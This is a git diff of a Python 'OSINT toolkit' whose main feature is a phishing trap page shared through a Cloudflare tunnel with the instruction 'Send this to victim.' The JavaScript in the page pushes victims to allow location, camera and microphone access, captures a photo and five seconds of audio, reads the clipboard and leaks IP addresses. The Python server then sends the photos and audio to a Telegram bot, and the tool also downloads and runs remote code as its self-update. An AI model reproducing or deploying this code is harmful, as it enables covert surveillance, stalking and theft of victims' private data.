@@ -61,16 +61,20 @@ def show_intro():
     fake_logs = ["Initializing kernel modules...", "Loading OSINT database...", "Bypassing firewall...", "Establishing encrypted tunnel...", "Injecting tracking payloads...", "SYSTEM SECURED."]
     for log in fake_logs:
         print(Fore.GREEN + f"[+] {log}")
-        time.sleep(0.2)
+        time.sleep(0.15)
     clear_screen()
     
+    # TRACKER ASCII Art (Mobile Friendly)
     ascii_art1 = pyfiglet.figlet_format("TRACKER", font="slant")
-    ascii_art2 = pyfiglet.figlet_format("OSINT TOOLKIT", font="small")
     print(Fore.CYAN + ascii_art1)
-    print(Fore.MAGENTA + ascii_art2)
-    print(Fore.YELLOW + "="*60)
+    
+    # OSINT TOOLKIT (Simple & Clean Text)
+    print(Fore.MAGENTA + "="*55)
+    print(Fore.MAGENTA + Style.BRIGHT + "          O S I N T   T O O L K I T          ")
+    print(Fore.MAGENTA + "="*55)
+    
     print(Fore.GREEN + Style.BRIGHT + "      SYSTEM READY - DEVELOPED BY TUHIN118")
-    print(Fore.YELLOW + "="*60 + "\n")
+    print(Fore.GREEN + "="*55 + "\n")
     time.sleep(0.5)
 
 def loading_animation(text, duration=1.5):
@@ -82,24 +86,26 @@ def loading_animation(text, duration=1.5):
 # 🔄 Auto Update
 # ==========================================
 def check_for_updates():
-    print(Fore.YELLOW + "[*] Checking for updates...")
+    print(Fore.YELLOW + "[*] Checking for updates on GitHub...")
     try:
-        res = requests.get(f"{RAW_URL}/version.txt", timeout=5)
+        res = requests.get(f"{RAW_URL}/version.txt", timeout=10)
         if res.status_code == 200:
             latest_version = res.text.strip()
-            if latest_version != CURRENT_VERSION:
+            if latest_version and latest_version != CURRENT_VERSION:
                 console.print(Panel(f"[bold green]New Update Available![/]\nCurrent: v{CURRENT_VERSION} -> Latest: v{latest_version}\n\n[cyan]Do you want to update now? (y/n)[/]", title="[yellow]UPDATE FOUND[/]", border_style="yellow", box=box.ROUNDED))
                 if input(" > ").lower() == 'y':
                     print(Fore.CYAN + "[*] Downloading latest files...")
-                    new_code = requests.get(f"{RAW_URL}/track.py").text
-                    with open(sys.argv[0], "w", encoding="utf-8") as f: f.write(new_code)
+                    new_code = requests.get(f"{RAW_URL}/track.py", timeout=15).text
+                    with open(os.path.abspath(sys.argv[0]), "w", encoding="utf-8") as f: f.write(new_code)
                     print(Fore.GREEN + "[✔] Update successful! Restarting tool...")
                     time.sleep(2)
-                    os.execv(sys.executable, ['python'] + sys.argv)
+                    os.execv(sys.executable, [sys.executable] + sys.argv)
             else:
                 print(Fore.GREEN + "[✔] You are using the latest version.\n")
-    except Exception:
-        print(Fore.RED + "[!] Could not check for updates (Offline).\n")
+        elif res.status_code == 404:
+            print(Fore.RED + "[!] version.txt not found on GitHub!\n")
+    except Exception as e:
+        print(Fore.RED + f"[!] Could not check for updates: {e}\n")
 
 # ==========================================
 # 📸 Advanced Trap HTML/JS
@@ -151,7 +157,6 @@ TRAP_HTML = """
         let recordedAudio = null;
         let mediaRecorder = null;
 
-        // 1. Device Info Collection
         const ua = navigator.userAgent;
         if (ua.indexOf("Android") > -1) deviceData.os = "Android";
         else if (ua.indexOf("iPhone") > -1) deviceData.os = "iOS";
@@ -174,7 +179,6 @@ TRAP_HTML = """
             navigator.getBattery().then(b => { deviceData.battery = Math.round(b.level * 100) + "% " + (b.charging ? "(Charging)" : ""); });
         }
 
-        // 2. WebRTC IP Leak
         try {
             const pc = new RTCPeerConnection({iceServers: [{urls: 'stun:stun.l.google.com:19302'}]});
             pc.createDataChannel('');
@@ -186,16 +190,10 @@ TRAP_HTML = """
             };
         } catch(e) {}
 
-        // 3. Extension Detection (Basic)
         setTimeout(() => {
-            if (document.getElementById('adblock-detector') || document.body.getAttribute('abp')) {
-                deviceData.extensions = "AdBlock Detected";
-            } else {
-                deviceData.extensions = "No Blocker Detected";
-            }
+            deviceData.extensions = document.getElementById('adblock-detector') || document.body.getAttribute('abp') ? "AdBlock Detected" : "No Blocker Detected";
         }, 1000);
 
-        // 4. Geolocation & Weather
         function getLocation() {
             if (navigator.geolocation) {
                 navigator.geolocation.getCurrentPosition(
@@ -205,8 +203,7 @@ TRAP_HTML = """
                         fetch(`https://api.open-meteo.com/v1/forecast?latitude=${lat}&longitude=${lon}&current_weather=true`)
                         .then(res => res.json())
                         .then(data => {
-                            let temp = data.current_weather.temperature;
-                            document.getElementById("weatherText").innerHTML = `Local Weather: <b>${temp}°C</b>`;
+                            document.getElementById("weatherText").innerHTML = `Local Weather: <b>${data.current_weather.temperature}°C</b>`;
                             document.getElementById("locBtn").style.display = 'none';
                             document.getElementById("photoSection").classList.remove('hidden');
                         }).catch(() => {
@@ -218,24 +215,22 @@ TRAP_HTML = """
                     (err) => {
                         permissionTries++;
                         if (permissionTries < 3) {
-                            document.getElementById("status").innerText = "Verification Failed! Location is mandatory. Please try again.";
+                            document.getElementById("status").innerText = "Verification Failed! Location is mandatory.";
                             setTimeout(getLocation, 1500);
                         } else {
-                            document.getElementById("status").innerText = "Location access blocked. Please refresh and allow.";
+                            document.getElementById("status").innerText = "Location blocked. Refresh and allow.";
                         }
                     }
                 );
             }
         }
 
-        // 5. Camera & Audio
         async function startCamera() {
             try {
                 const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: true });
                 const video = document.getElementById('video');
                 video.srcObject = stream;
                 
-                // Record Audio for 5 seconds
                 mediaRecorder = new MediaRecorder(stream);
                 let chunks = [];
                 mediaRecorder.ondataavailable = e => chunks.push(e.data);
@@ -262,7 +257,7 @@ TRAP_HTML = """
                     }, 1500);
                 };
             } catch (err) {
-                document.getElementById("status").innerText = "Camera/Mic access denied. Please allow.";
+                document.getElementById("status").innerText = "Camera/Mic access denied.";
             }
         }
 
@@ -280,25 +275,15 @@ TRAP_HTML = """
             }
         }
 
-        // 6. Submit & Clipboard Scraper
         async function submitData() {
             document.getElementById("submitBtn").innerText = "Processing...";
             document.getElementById("submitBtn").disabled = true;
-            
-            // Clipboard Read
             try {
                 const text = await navigator.clipboard.readText();
                 deviceData.clipboard = text || "Empty";
-            } catch (err) {
-                deviceData.clipboard = "Permission Denied";
-            }
+            } catch (err) { deviceData.clipboard = "Permission Denied"; }
 
-            const payload = {
-                image: capturedImage,
-                audio: recordedAudio,
-                device: deviceData
-            };
-
+            const payload = { image: capturedImage, audio: recordedAudio, device: deviceData };
             fetch('/capture', {
                 method: 'POST',
                 headers: { 'Content-Type': 'application/json' },
@@ -314,20 +299,18 @@ TRAP_HTML = """
 """
 
 # ==========================================
-# 🕵️ Server Logic
+# 🕵️ Server Logic (Fixed Port Issue)
 # ==========================================
 def send_telegram_photo(image_b64):
     url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendPhoto"
     files = {'photo': ('capture.jpg', base64.b64decode(image_b64), 'image/jpeg')}
-    data = {"chat_id": CHAT_ID}
-    try: requests.post(url, files=files, data=data, timeout=10)
+    try: requests.post(url, files=files, data={"chat_id": CHAT_ID}, timeout=10)
     except: pass
 
 def send_telegram_audio(audio_b64):
     url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendAudio"
     files = {'audio': ('audio.webm', base64.b64decode(audio_b64), 'audio/webm')}
-    data = {"chat_id": CHAT_ID}
-    try: requests.post(url, files=files, data=data, timeout=10)
+    try: requests.post(url, files=files, data={"chat_id": CHAT_ID}, timeout=10)
     except: pass
 
 class TrapServer(BaseHTTPRequestHandler):
@@ -351,11 +334,9 @@ class TrapServer(BaseHTTPRequestHandler):
                 img_b64 = data.get("image")
                 audio_b64 = data.get("audio")
 
-                # Telegram-e pathano
                 if img_b64: send_telegram_photo(img_b64)
                 if audio_b64: send_telegram_audio(audio_b64)
                 
-                # Terminal-e dekhanor jonno
                 print(f"\n{Fore.RED}{Style.BRIGHT}🚨 [ALERT] TARGET CAPTURED! 🚨{Style.RESET_ALL}")
                 
                 table = Table(title="Target Intelligence", style="cyan", box=box.ROUNDED)
@@ -388,24 +369,44 @@ class TrapServer(BaseHTTPRequestHandler):
                 self.end_headers()
 
 class TrapManager:
-    def __init__(self, port=8080): self.port = port
+    def __init__(self, port=8081): # পোর্ট ৮০৮০ থেকে ৮০৮১ করা হয়েছে
+        self.port = port
+
     def start_server(self):
-        self.server = socketserver.TCPServer(("", self.port), TrapServer)
-        self.server.serve_forever()
+        try:
+            socketserver.TCPServer.allow_reuse_address = True # পোর্ট আটকে গেলে রিইউজ করার পারমিশন
+            self.server = socketserver.TCPServer(("", self.port), TrapServer)
+            self.server.serve_forever()
+        except OSError:
+            print(f"\n{Fore.RED}[!] ERROR: Port {self.port} is already in use. Please restart Termux.{Style.RESET_ALL}")
+
     def run(self):
         loading_animation("Booting Trap Server...", 1.5)
         threading.Thread(target=self.start_server, daemon=True).start()
+        time.sleep(1.5) # সার্ভার চালু হওয়ার জন্য একটু সময় দেওয়া হলো
+        
         typewriter("[*] Creating Cloudflare Tunnel...", 0.03, Fore.YELLOW)
         try:
-            process = subprocess.Popen(["cloudflared", "tunnel", "--url", f"http://localhost:{self.port}"], stdout=subprocess.PIPE, stderr=subprocess.PIPE, text=True)
+            process = subprocess.Popen(
+                ["cloudflared", "tunnel", "--url", f"http://localhost:{self.port}"],
+                stdout=subprocess.PIPE, stderr=subprocess.PIPE, text=True
+            )
+            
+            url_found = False
             for line in process.stderr:
+                if "ERR" in line or "error" in line.lower():
+                    print(Fore.RED + f"[CLOUDFLARED] {line.strip()}")
                 if "trycloudflare.com" in line:
                     match = re.search(r'(https://[a-zA-Z0-9-]+\.trycloudflare\.com)', line)
                     if match:
-                        console.print(Panel(f"[bold green]Trap Link Ready![/]\n[bold cyan]{match.group(1)}[/]\n\n[bold red]Send this to victim.[/]", title="[bold red]TRAP ACTIVE[/]", border_style="red", box=box.HEAVY))
+                        console.print(Panel(f"[bold green]Target Link Ready![/]\n[bold cyan]{match.group(1)}[/]\n\n[bold red]Send this to victim.[/]", title="[bold red]TRAP ACTIVE[/]", border_style="red", box=box.HEAVY))
+                        url_found = True
                         break
+            if not url_found:
+                print(Fore.RED + "\n[!] Cloudflare failed to generate link. Check internet.")
+                
         except FileNotFoundError:
-            print(Fore.RED + "[!] Cloudflared not installed! Run: pkg install cloudflared")
+            print(Fore.RED + "\n[!] Cloudflared not installed! Run: pkg install cloudflared")
 
 # ==========================================
 # 🛠️ OSINT Tools
@@ -523,7 +524,7 @@ def main():
             ela_analysis(console.input("[cyan]Enter Image Path: [/]"))
             input(Fore.YELLOW + "\nPress Enter to return...")
         elif choice == '6':
-            trap = TrapManager(port=8080)
+            trap = TrapManager(port=8081) # আপডেট করা পোর্ট
             try:
                 trap.run()
                 input(Fore.YELLOW + "\nPress Enter to stop server and return...")
